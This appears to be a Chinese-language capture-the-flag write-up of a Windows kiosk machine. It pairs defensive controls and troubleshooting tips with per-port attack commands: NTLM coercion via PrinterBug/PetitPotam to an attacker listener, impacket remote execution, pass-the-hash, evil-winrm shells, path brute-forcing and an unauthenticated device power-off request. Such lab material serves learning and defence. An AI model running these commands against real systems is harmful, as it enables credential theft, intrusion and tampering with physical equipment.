+<h2 id="7-防御视角：每个环节该有什么控制"><a href="#7-防御视角：每个环节该有什么控制" class="headerlink" title="7. 防御视角：每个环节该有什么控制"></a>7. 防御视角：每个环节该有什么控制</h2><table>
+<thead>
+<tr>
+<th>环节</th>
+<th>应有控制</th>
+<th>本题现状</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>/api/status</code></td>
+<td>需要认证；序列号不算秘密，不该当密码</td>
+<td>❌ 无鉴权直出</td>
+</tr>
+<tr>
+<td>设备密码</td>
+<td>独立强密码 + 出厂强制修改</td>
+<td>❌ 序列号直接当密码</td>
+</tr>
+<tr>
+<td>Dashboard 凭据展示</td>
+<td>不展示，或只展示用户名+改密入口</td>
+<td>❌ 明文展示 kiosk 密码</td>
+</tr>
+<tr>
+<td>kiosk 账户</td>
+<td>禁用 RDP；用 Assigned Access &#x2F; Shell Launcher 锁定</td>
+<td>❌ 可 RDP 且权限足以跑任意程序</td>
+</tr>
+<tr>
+<td>kiosk 错误处理</td>
+<td>弹窗不提供可外部打开的链接</td>
+<td>❌ 支持链接拉起系统 Edge</td>
+</tr>
+<tr>
+<td>Edge 策略</td>
+<td>禁用 <code>Ctrl+O</code>、下载、地址栏</td>
+<td>❌ 全开</td>
+</tr>
+<tr>
+<td>MySQL 服务身份</td>
+<td><code>NT SERVICE\MySQL80</code> 虚拟账户</td>
+<td>❌ LocalSystem</td>
+</tr>
+<tr>
+<td><code>plugin_dir</code> ACL</td>
+<td>仅 Administrators + SERVICE 可写</td>
+<td>❌ <code>Authenticated Users:(I)(M)</code></td>
+</tr>
+<tr>
+<td>凭据管理</td>
+<td>不硬编码；用 Windows 凭据管理器或托管身份</td>
+<td>❌ <code>.bat</code> 明文</td>
+</tr>
+<tr>
+<td>运行时检测</td>
+<td>Sysmon：mysqld 加载非签名 DLL、mysqld 起 cmd.exe</td>
+<td>⚠️ Sysmon 在跑，无告警</td>
+</tr>
+</tbody></table>
+<p><strong>三个最值得单独强调的点：</strong></p>
+<ol>
+<li><p><strong><code>secure_file_priv = NULL</code> 给人虚假的安全感。</strong> 它只约束 <code>INTO OUTFILE</code>&#x2F;<code>LOAD_FILE</code>，UDF 走 <code>LoadLibrary</code>，是完全独立的通道。要防 UDF，唯一的办法是<strong>把 <code>plugin_dir</code> 设成不可写的受保护目录</strong>（并配合 <code>plugin_dir</code> 只读挂载）。</p>
+</li>
+<li><p><strong>kiosk 逃逸的根因不是”浏览器能开”，而是”错误处理把系统资源交出去了”。</strong> 只要应用在受限会话里调用 <code>shell.openExternal</code>、<code>ShellExecute</code>、<code>Process.Start</code> 去打开浏览器&#x2F;文件夹&#x2F;帮助文档，就等于把整个桌面还给了用户。正确的做法是错误页在应用内渲染，或者用受限的 <code>msedge --kiosk</code> 且组策略锁死文件对话框。</p>
+</li>
+<li><p><strong><code>nxc</code> 的 <code>[-]</code> 不等于密码错。</strong> 判读协议层错误（<code>SSL_NOT_ALLOWED_BY_SERVER</code>、<code>ACCESS_DENIED</code>、<code>STATUS_LOGON_FAILURE</code>）能省下大量瞎猜时间。</p>
+</li>
+</ol>
+<hr>
+<h2 id="附：坑位速查表"><a href="#附：坑位速查表" class="headerlink" title="附：坑位速查表"></a>附：坑位速查表</h2><table>
+<thead>
+<tr>
+<th>#</th>
+<th>现象</th>
+<th>原因</th>
+<th>解法</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td><code>curl https://ip:8443</code> 报 <code>wrong version number</code></td>
+<td>8443 是明文 HTTP</td>
+<td>改用 <code>http://</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>xfreerdp 报 <code>SSL_NOT_ALLOWED_BY_SERVER</code></td>
+<td>靶机关了 NLA</td>
+<td>加 <code>/sec:rdp</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>DownloadString</code> 报 <code>Unable to connect</code></td>
+<td>.NET 走系统代理</td>
+<td>改 <code>curl.exe</code> &#x2F; <code>certutil</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>小文件能传、7KB DLL 传不过去</td>
+<td>tun0 MTU 1500 导致大包被丢</td>
+<td><code>ip link set tun0 mtu 1200</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td><code>copy</code> 返回成功但文件不存在</td>
+<td>cmd copy 在此环境失效</td>
+<td>改 <code>Copy-Item</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td><code>sys_eval</code> 里路径少了反斜杠</td>
+<td>MySQL 把 <code>\U</code> 等当转义</td>
+<td>写 <code>\\</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td>查询结果变成 <code>0x6E74...</code></td>
+<td>UDF 返回 binary + 客户端 <code>--binary-as-hex</code></td>
+<td><code>cast(... as char)</code> 或 <code>sys_exec</code> 重定向到文件</td>
+</tr>
+<tr>
+<td>8</td>
+<td><code>impacket-wmiexec</code> 无输出卡死</td>
+<td>445 被 filtered</td>
+<td>走 RDP，别浪费时间</td>
+</tr>
+<tr>
+<td>9</td>
+<td><code>nxc winrm</code> 返回 <code>[-]</code></td>
+<td>账户不在 Remote Management Users 组</td>
+<td>不等于密码错，改试 RDP</td>
+</tr>
+<tr>
+<td>10</td>
+<td><code>dir /s /b</code> 后终端卡住</td>
+<td>node_modules 几十万行输出淹没缓冲区</td>
+<td>加 <code>findstr</code> 过滤或限定目录</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="附：方法论总结"><a href="#附：方法论总结" class="headerlink" title="附：方法论总结"></a>附：方法论总结</h2><p>这题的价值在于它把<strong>三类完全不同的缺陷</strong>串成了一条链：</p>
+<ol>
+<li><strong>认证设计缺陷</strong>（serial-as-password）—— 属于”设计级”，扫描器扫不出来</li>
+<li><strong>受限环境逃逸</strong>（kiosk 错误处理 → 系统浏览器）—— 属于”架构级”，需要理解产品逻辑</li>
+<li><strong>系统配置错误</strong>（LocalSystem + 可写 plugin_dir + 硬编码密码）—— 属于”运维级”，靠枚举发现</li>
+</ol>
+<p><strong>打这类题的实战心法：</strong></p>
+<ul>
+<li><strong>先看 <code>whoami /priv</code> 再选提权路线。</strong> 没有 <code>SeImpersonate</code> 就别碰 Potato，没有 <code>SeDebug</code> 就别想 dump LSASS。</li>
+<li><strong><code>C:\ProgramData</code>、<code>C:\Users\Public</code>、服务 binary 目录</strong> 是 Windows 上找硬编码凭据的三个必查点。</li>
+<li><strong>端口 filtered 和 closed 的区别决定了攻击面。</strong> 445 filtered 直接砍掉半个 impacket 工具箱。</li>
+<li><strong>受限环境里，”让正常流程失败”比”找漏洞”更有效。</strong> 错误处理路径的权限检查往往比正常路径松。</li>
+<li><strong>能一步到位就不要搭脚手架。</strong> 弹一个系统原生对话框、借一个现成浏览器，比写 payload、开监听、打通回连都快得多——kiosk 这类目标，最短路径永远在它的错误处理里。</li>
+</ul>
+<hr>
+<h2 id="附：端口逐个拆解——每个端口正常该怎么打"><a href="#附：端口逐个拆解——每个端口正常该怎么打" class="headerlink" title="附：端口逐个拆解——每个端口正常该怎么打"></a>附：端口逐个拆解——每个端口正常该怎么打</h2><p>前面写的是「这题的路」。这一节换个视角：<strong>把每个开放端口当成独立靶标，看正常情况下该对它做什么</strong>。真实环境里你不知道哪条路通，所以每个端口都得有一套标准动作，靠反应速度和判断顺序取胜，而不是靠碰运气。</p>
+<p>先看总表，后面逐个展开。</p>
+<table>
+<thead>
+<tr>
+<th>端口</th>
+<th>服务</th>
+<th>本题状态</th>
+<th>正常情况下值不值得投入</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>135&#x2F;tcp</td>
+<td>MSRPC Endpoint Mapper</td>
+<td>open</td>
+<td>中——看能否匿名枚举、能否被强制认证</td>
+</tr>
+<tr>
+<td>139&#x2F;tcp</td>
+<td>NetBIOS Session</td>
+<td><strong>filtered</strong></td>
+<td>低——但要看是 filtered 还是 closed</td>
+</tr>
+<tr>
+<td>445&#x2F;tcp</td>
+<td>SMB</td>
+<td><strong>filtered</strong></td>
+<td>低——它一挂，半个 impacket 工具箱就废了</td>
+</tr>
+<tr>
+<td>3389&#x2F;tcp</td>
+<td>RDP</td>
+<td>open</td>
+<td><strong>高</strong>——唯一能拿到桌面的入口</td>
+</tr>
+<tr>
+<td>5985&#x2F;tcp</td>
+<td>WinRM</td>
+<td>open</td>
+<td>高——只要凭据对，一击必杀</td>
+</tr>
+<tr>
+<td>8443&#x2F;tcp</td>
+<td>HTTP (HTTPAPI)</td>
+<td>open</td>
+<td><strong>最高</strong>——本题入口</td>
+</tr>
+<tr>
+<td>3306&#x2F;tcp</td>
+<td>MySQL</td>
+<td>仅 127.0.0.1</td>
+<td>拿到 shell 后的提权跳板</td>
+</tr>
+<tr>
+<td>33060&#x2F;tcp</td>
+<td>MySQL X Protocol</td>
+<td>open</td>
+<td>中——常被忽略的旁路</td>
+</tr>
+<tr>
+<td>47001&#x2F;tcp</td>
+<td>WinRM over HTTPAPI</td>
+<td>open</td>
+<td>低——5985 的影子</td>
+</tr>
+<tr>
+<td>49664-49669</td>
+<td>RPC 动态端口</td>
+<td>open</td>
+<td>低——跟着 135 走</td>
+</tr>
+</tbody></table>
+<h3 id="135-tcp-—-MSRPC"><a href="#135-tcp-—-MSRPC" class="headerlink" title="135&#x2F;tcp — MSRPC"></a>135&#x2F;tcp — MSRPC</h3><p>Endpoint Mapper。它本身不提供业务功能，但它是<strong>所有 RPC 服务的目录服务</strong>：任何 RPC 客户端先连 135 问「某某接口在哪个端口」，然后才去连那个动态端口（本题的 49664-49669 就是这么来的）。</p>
+<p>正常情况下要做四件事：</p>
+<p><strong>① 看能不能匿名枚举。</strong> 老系统上 <code>rpcclient</code> 空会话能直接吐出用户、组、共享：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">rpcclient -U <span class="string">&#x27;&#x27;</span> -N 10.129.223.240</span><br><span class="line">rpcclient $&gt; enumdomusers</span><br><span class="line">rpcclient $&gt; enumdomgroups</span><br><span class="line">rpcclient $&gt; querydominfo</span><br></pre></td></tr></table></figure>
+
+<p>现代 Windows（Server 2016 以后）默认禁止匿名枚举，返回 <code>NT_STATUS_ACCESS_DENIED</code> 是正常的，不用纠结。也可以直接上：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">enum4linux-ng -A 10.129.223.240</span><br><span class="line">nxc smb 10.129.223.240 -u <span class="string">&#x27;&#x27;</span> -p <span class="string">&#x27;&#x27;</span> --shares</span><br></pre></td></tr></table></figure>
+
+<p><strong>② 枚举接口列表。</strong> 知道装了哪些 RPC 服务，就知道这台机器跑什么业务组件：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">impacket-rpcdump 10.129.223.240 | <span class="built_in">tee</span> rpc_endpoints.txt</span><br></pre></td></tr></table></figure>
+
+<p>输出里认几个关键 UUID：<code>12345778-1234-abcd-...</code> 是 LSARPC，<code>e1af8308-5d1f-11c9-91a4-08002b14a0fa</code> 是 EPM 自己，<code>c681d488-...</code> 是 DRS（域控才有），<code>12345678-1234-abcd-ef00-0123456789ab</code> 是 spoolss（打印服务，<strong>这个出现就说明 PrinterBug 有戏</strong>）。</p>
+<p><strong>③ 判断能不能被强制认证（coerce）。</strong> 这是 135 最有价值的用法。只要目标上有打印服务或 EFSNRPC，就能让它主动来连你的机器，从而窃取 NetNTLMv2 哈希去离线爆破，或者配合 AD CS 打 relay：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 先起监听</span></span><br><span class="line">responder -I tun0 -v</span><br><span class="line"></span><br><span class="line"><span class="comment"># PrinterBug</span></span><br><span class="line">python3 printerbug.py <span class="string">&#x27;KIOSK-042/KioskUser:K!0sk2026#@10.129.223.240&#x27;</span> 10.10.16.195</span><br><span class="line"><span class="comment"># PetitPotam</span></span><br><span class="line">python3 PetitPotam.py -u KioskUser -p <span class="string">&#x27;K!0sk2026#&#x27;</span> -d KIOSK-042 10.10.16.195 10.129.223.240</span><br></pre></td></tr></table></figure>
+
+<p>本题没走这条：<code>KioskUser</code> 是本地账户，且 135 上暴露的接口里没有可直接调用的 spoolss&#x2F;EFSRPC 触发点，回连地址也没法从 kiosk 那一侧解析。但在域环境里，这条路的成功率极高——<strong>域内任何一台机器的任意一个域账户，往往就足够打穿</strong>。</p>
+<p><strong>④ DCOM 横向。</strong> 135 开着意味着 DCOM 可协商，理论上能用 <code>impacket-dcomexec</code> 起 shell。但它默认依赖 445 回连（SMB 取输出），本题 445 filtered，所以不值得试：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">impacket-dcomexec <span class="string">&#x27;KIOSK-042/KioskUser:K!0sk2026#@10.129.223.240&#x27;</span> <span class="string">&#x27;whoami&#x27;</span></span><br><span class="line"><span class="comment"># → 卡住直到超时，因为要连 445</span></span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p><strong>判断要点</strong>：135 开着但 445 挂了，等于「有目录没货架」。别在 DCOM&#x2F;wmiexec 上耗时间，转 RDP 或 WinRM。</p>
+</blockquote>
+<h3 id="139-445-tcp-—-SMB（本题被-filter）"><a href="#139-445-tcp-—-SMB（本题被-filter）" class="headerlink" title="139&#x2F;445&#x2F;tcp — SMB（本题被 filter）"></a>139&#x2F;445&#x2F;tcp — SMB（本题被 filter）</h3><p>这两个端口是 Windows 渗透的主战场，<code>nmap</code> 报 <strong>filtered</strong> 而不是 closed，说明是防火墙 DROP 而不是没有服务——差别很大：</p>
+<ul>
+<li><strong>closed</strong>：主机回了 RST，服务真没开。</li>
+<li><strong>filtered</strong>：包被丢弃，没有任何回应（或 ICMP 禁止）。<strong>服务很可能开着，只是不给你连。</strong></li>
+</ul>
+<p>确认手段：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">nmap -p139,445 -Pn --reason 10.129.223.240</span><br><span class="line"><span class="comment"># 看 REASON 列：no-response 是 DROP，reset 是 closed</span></span><br><span class="line"></span><br><span class="line">nc -zv -w3 10.129.223.240 445</span><br></pre></td></tr></table></figure>
+
+<p>如果确实是 filtered，先问一句「是不是只对某些源开放」：换源端口、换源 IP（如果有第二块网卡&#x2F;跳板）、试 IPv6，都值得试一次。但从外网入口进来基本没戏。</p>
+<p>若 445 是通的，标准动作是一整套（本题用不上，但必须会）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 版本与安全配置</span></span><br><span class="line">nmap -p445 --script smb-os-discovery,smb-security-mode,smb2-security-mode,smb-vuln-* 10.129.223.240</span><br><span class="line"></span><br><span class="line"><span class="comment"># 共享枚举（有凭据 / 空会话）</span></span><br><span class="line">nxc smb 10.129.223.240 -u KioskUser -p <span class="string">&#x27;K!0sk2026#&#x27;</span> --shares --<span class="built_in">users</span> --<span class="built_in">groups</span> --loggedon-users</span><br><span class="line">smbclient -L //10.129.223.240 -U <span class="string">&#x27;KIOSK-042/KioskUser%K!0sk2026#&#x27;</span></span><br><span class="line">smbmap -H 10.129.223.240 -u KioskUser -p <span class="string">&#x27;K!0sk2026#&#x27;</span> -R</span><br><span class="line"></span><br><span class="line"><span class="comment"># 远程执行三件套</span></span><br><span class="line">impacket-wmiexec <span class="string">&#x27;KIOSK-042/KioskUser:K!0sk2026#@10.129.223.240&#x27;</span> <span class="string">&#x27;whoami&#x27;</span></span><br><span class="line">impacket-psexec <span class="string">&#x27;KIOSK-042/Administrator:pass@10.129.223.240&#x27;</span></span><br><span class="line">impacket-smbexec <span class="string">&#x27;KIOSK-042/Administrator:pass@10.129.223.240&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 哈希传递（不需要明文）</span></span><br><span class="line">impacket-wmiexec -hashes :&lt;NTLM&gt; <span class="string">&#x27;KIOSK-042/Administrator@10.129.223.240&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>记住这条链</strong>：<code>445 通 + 本地管理员哈希 = 直接 SYSTEM</code>。这也是为什么 445 一关，整题的难度会陡增一个档次。</p>
+<h3 id="3389-tcp-—-RDP"><a href="#3389-tcp-—-RDP" class="headerlink" title="3389&#x2F;tcp — RDP"></a>3389&#x2F;tcp — RDP</h3><p>本题唯一的落脚点。RDP 的价值不在于漏洞，而在于<strong>它能给你一个完整的桌面</strong>——图形界面里可以点、可以开程序、可以看剪贴板，对一个被锁死的 kiosk 应用来说，桌面就是最大的突破口。</p>
+<p><strong>① 先探协议层，别急着连。</strong> RDP 的失败原因特别多，一个个读：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">nxc rdp 10.129.223.240 -u KioskUser -p <span class="string">&#x27;K!0sk2026#&#x27;</span></span><br><span class="line"><span class="comment"># → SSL_NOT_ALLOWED_BY_SERVER：NLA 关闭，客户端必须走裸 RDP</span></span><br><span class="line"><span class="comment"># → STATUS_LOGON_FAILURE：密码错</span></span><br><span class="line"><span class="comment"># → ACCOUNT_DISABLED / ACCOUNT_LOCKED_OUT：账户状态问题</span></span><br><span class="line"><span class="comment"># → STATUS_ACCOUNT_RESTRICTION：登录时段/工作站限制</span></span><br><span class="line"></span><br><span class="line">nmap -p3389 --script rdp-enum-encryption,rdp-ntlm-info 10.129.223.240</span><br></pre></td></tr></table></figure>
+
+<p><code>rdp-ntlm-info</code> 能直接吐出 NetBIOS 域名、DNS 名、操作系统版本，<strong>在没凭据的时候这就是免费的指纹识别</strong>。</p>
+<p><strong>② 连。</strong> 不同客户端对 NLA 的默认行为不一样，<code>/sec:rdp</code> 是本题的钥匙：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># Linux（本机用 xfreerdp3 或 xfreerdp）</span></span><br><span class="line">xfreerdp3 /v:10.129.223.240 /u:KioskUser /p:<span class="string">&#x27;K!0sk2026#&#x27;</span> /cert:ignore /sec:rdp</span><br><span class="line">xfreerdp3 /v:10.129.223.240 /u:KioskUser /p:<span class="string">&#x27;K!0sk2026#&#x27;</span> /cert:ignore /sec:rdp /dynamic-resolution +clipboard</span><br><span class="line"></span><br><span class="line"><span class="comment"># 有哈希没明文（需要目标允许 Restricted Admin 模式）</span></span><br><span class="line">xfreerdp3 /v:10.129.223.240 /u:Administrator /pth:&lt;NTLM&gt; /cert:ignore /sec:rdp</span><br><span class="line"></span><br><span class="line"><span class="comment"># Windows 自带</span></span><br><span class="line">mstsc /v:10.129.223.240</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p><code>/pth:</code> 能不能用，取决于目标是否开了 <code>DisableRestrictedAdmin=0</code>。默认是<strong>关的</strong>，所以哈希传 RDP 这条在真实环境里成功率一般。</p>
+</blockquote>
+<p><strong>③ 登录之后的标准化动作。</strong> 别一进去就瞎点，按顺序：</p>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">whoami /all          :: 身份 + 组 + 权限，一眼定路线</span><br><span class="line">hostname &amp; systeminfo | <span class="built_in">findstr</span> /B /C:&quot;OS Name&quot; /C:&quot;OS Version&quot;</span><br><span class="line"><span class="built_in">net</span> user             :: 本地账户列表</span><br><span class="line"><span class="built_in">net</span> localgroup Administrators</span><br><span class="line">query session        :: 有几个会话，有没有别人的</span><br></pre></td></tr></table></figure>
+
+<p>如果发现自己已经在一个<strong>受限会话</strong>里（kiosk、Assigned Access、Shell Launcher），那就别想着「开个 cmd」——先看这个壳是怎么限制你的：任务管理器能不能调出来、<code>Ctrl+Shift+Esc</code> 有没有被拦、应用内有没有能拉起外部程序的入口。本题的所有思路都是从这一步推出来的。</p>
+<p><strong>④ RDP 的其他用途</strong>（知道就好，本题不涉及）：会话劫持 <code>tscon &lt;id&gt; /dest:rdp-tcp#0</code>（要 SYSTEM）、<code>RDP 中间人</code>（需证书）、BlueKeep CVE-2019-0708（仅 Win7&#x2F;2008）。现代 Windows 上 RDP 本身极少有可直接利用的 RCE。</p>
+<h3 id="5985-tcp-—-WinRM"><a href="#5985-tcp-—-WinRM" class="headerlink" title="5985&#x2F;tcp — WinRM"></a>5985&#x2F;tcp — WinRM</h3><p>Windows 远程管理，本质是 SOAP over HTTP。<strong>它是权限验证最快、最干净的入口</strong>——只要有凭据且账户在 <code>Remote Management Users</code> 组里，一条命令就是 SYSTEM 级 shell。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 认证测试</span></span><br><span class="line">nxc winrm 10.129.223.240 -u KioskUser -p <span class="string">&#x27;K!0sk2026#&#x27;</span></span><br><span class="line">nxc winrm 10.129.223.240 -u KioskUser -H &lt;NTLM&gt;      <span class="comment"># 哈希</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 交互式 shell</span></span><br><span class="line">evil-winrm -i 10.129.223.240 -u KioskUser -p <span class="string">&#x27;K!0sk2026#&#x27;</span></span><br><span class="line">evil-winrm -i 10.129.223.240 -u Administrator -H &lt;NTLM&gt;</span><br><span class="line"></span><br><span class="line"><span class="comment"># 单条命令</span></span><br><span class="line">impacket-wmiexec 也可，但 WinRM 更稳：</span><br><span class="line">nxc winrm 10.129.223.240 -u Administrator -p <span class="string">&#x27;pass&#x27;</span> -x <span class="string">&#x27;whoami&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>本题的坑值得单独记</strong>：<code>nxc winrm</code> 返回 <code>[-]</code> 时，第一反应是「密码错了」——错。<code>[-]</code> 只表示<strong>这次认证没通过</strong>，原因可能是：</p>
+<ul>
+<li>密码错（<code>STATUS_LOGON_FAILURE</code>）</li>
+<li>账户不在 <code>Remote Management Users</code> &#x2F; <code>Administrators</code> 组（<strong>本题就是这条</strong>，服务端直接拒绝，不告诉你原因）</li>
+<li>WinRM 服务没配 <code>AllowUnencrypted</code>、或者只监听 HTTPS</li>
+</ul>
+<p>所以看到 <code>[-]</code> 之后，<strong>一定要换一个协议验证同一组凭据</strong>（RDP、SMB、LDAP），确认密码本身对不对。本题就是靠 RDP 证明了凭据有效。</p>
+<blockquote>
+<p>另外：5986 是 WinRM over HTTPS，如果只开 5986 不开 5985，<code>evil-winrm</code> 要加 <code>-S</code>。</p>
+</blockquote>
+<h3 id="8443-tcp-—-HTTP（本题入口）"><a href="#8443-tcp-—-HTTP（本题入口）" class="headerlink" title="8443&#x2F;tcp — HTTP（本题入口）"></a>8443&#x2F;tcp — HTTP（本题入口）</h3><p><code>nmap</code> 把它标成 <code>http</code> 而不是 <code>https-alt</code>，这个细节就是本题的第一个突破口：<strong>8443 上跑的是明文 HTTP</strong>。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -s -i http://10.129.223.240:8443/ | <span class="built_in">head</span> -20</span><br><span class="line"><span class="comment"># Server: Microsoft-HTTPAPI/2.0</span></span><br></pre></td></tr></table></figure>
+
+<p><code>Microsoft-HTTPAPI/2.0</code> 这个 banner 很有信息量：<strong>它不是 IIS</strong>（IIS 会写 <code>Microsoft-IIS/10.0</code>），而是 .NET <code>HttpListener</code> 或者某个自研 Windows 服务通过 <code>http.sys</code> 注册的端点。这意味着：多半是个 C# 写的小服务、路由和鉴权都是手搓的、<strong>默认没有 IIS 那套安全基线</strong>。</p>
+<p>对这种自研 HTTP 服务，标准流程是：</p>
+<p><strong>① 抓全部响应头，看安全配置。</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s -D- -o /dev/null http://10.129.223.240:8443/</span><br></pre></td></tr></table></figure>
+
+<p>本题直接吐出了 <code>Access-Control-Allow-Origin: *</code> 和 <code>Access-Control-Allow-Methods: GET POST PUT OPTIONS</code>——<strong>CORS 全开</strong>。单看这一条不算漏洞，但它说明开发者对安全头基本没概念，后面大概率还有更严重的。</p>
+<p><strong>② 目录&#x2F;路径爆破。</strong> 自研服务的路径往往很语义化（<code>/api/...</code>、<code>/admin</code>、<code>/status</code>）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ffuf -u http://10.129.223.240:8443/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -mc 200,204,301,302,401,403 -fs 0</span><br><span class="line">dirsearch -u http://10.129.223.240:8443 -e aspx,ashx,asmx,json,config</span><br></pre></td></tr></table></figure>
+
+<p>本题 <code>/api/status</code> 是未鉴权的，直接吐了设备序列号——这就是整条链的起点。</p>
+<p><strong>③ 看 JS &#x2F; 前端资源。</strong> 自研服务的接口名经常硬编码在页面脚本里，比盲猜快十倍：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -s http://10.129.223.240:8443/login | grep -oE <span class="string">&#x27;(src|href)=&quot;[^&quot;]+&quot;&#x27;</span></span><br><span class="line">curl -s http://10.129.223.240:8443/js/app.js | grep -oiE <span class="string">&#x27;&quot;/?api/[a-z/]+&quot;&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>④ 试默认凭据、试「不是密码的密码」。</strong> 本题的序列号（<code>NX-DH-2024-B7042</code>）本身就该被当成候选密码。这个思路在 IoT &#x2F; 设备管理面板上几乎百发百中——<strong>设备出厂时往往就用序列号、MAC、型号当默认密码</strong>。任何能从 banner、错误页、API 返回值里拿到的设备标识，都该往密码框里塞一次。</p>
+<p><strong>⑤ 逐个接口测鉴权。</strong> 拿到一个未鉴权接口后，把同目录下的兄弟接口按「读→写→执行」的顺序全试一遍：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">curl -s http://10.129.223.240:8443/api/status</span><br><span class="line">curl -s http://10.129.223.240:8443/api/devices</span><br><span class="line">curl -s -X POST http://10.129.223.240:8443/api/scanner/power -H <span class="string">&#x27;Content-Type: application/json&#x27;</span> -d <span class="string">&#x27;&#123;&quot;powered&quot;:false&#125;&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>很多自研服务的鉴权是「页面级」而不是「接口级」</strong>：登录页做了校验，但 API 路由忘了加中间件。本题的 <code>/api/scanner/power</code> 就是带着 cookie 就能直接调的，而它控制的是<strong>物理设备的电源</strong>——这种「控制面接口无鉴权」是设备管理类系统里最典型的缺陷。</p>
+<p><strong>⑥ 记住这类系统的思路</strong>：拿到控制权之后不要只想着「读数据」，要想「<strong>我能让它做什么异常的事</strong>」。关电源、改配置、发指令——把正常业务流程打断，往往是通往下一层的最短路径。</p>
+<h3 id="3306-33060-tcp-—-MySQL"><a href="#3306-33060-tcp-—-MySQL" class="headerlink" title="3306 &#x2F; 33060&#x2F;tcp — MySQL"></a>3306 &#x2F; 33060&#x2F;tcp — MySQL</h3><p>本题 MySQL 只监听 <code>127.0.0.1:3306</code>，从外部打不到。但扫到了 <strong><code>0.0.0.0:33060</code></strong>（MySQL X Protocol，8.0 起的新协议，默认监听全网卡），这个端口常被忽视——它和 3306 用同一套账户，只是传输协议不同。</p>
+<p><strong>shell 内碰到本地 3306 的标准动作：</strong></p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 先确认能不能连（通常需要密码，但有时是空/默认）</span></span><br><span class="line">mysql <span class="literal">-u</span> root <span class="literal">-p</span></span><br><span class="line">mysql <span class="literal">-u</span> root            <span class="comment"># 空密码试一下</span></span><br></pre></td></tr></table></figure>
+
+<p>拿到凭据（本题是从 <code>C:\ProgramData\HTB Airways\refresh-dates.bat</code> 里读出来的明文）之后，先做三件事，别急着上 UDF：</p>
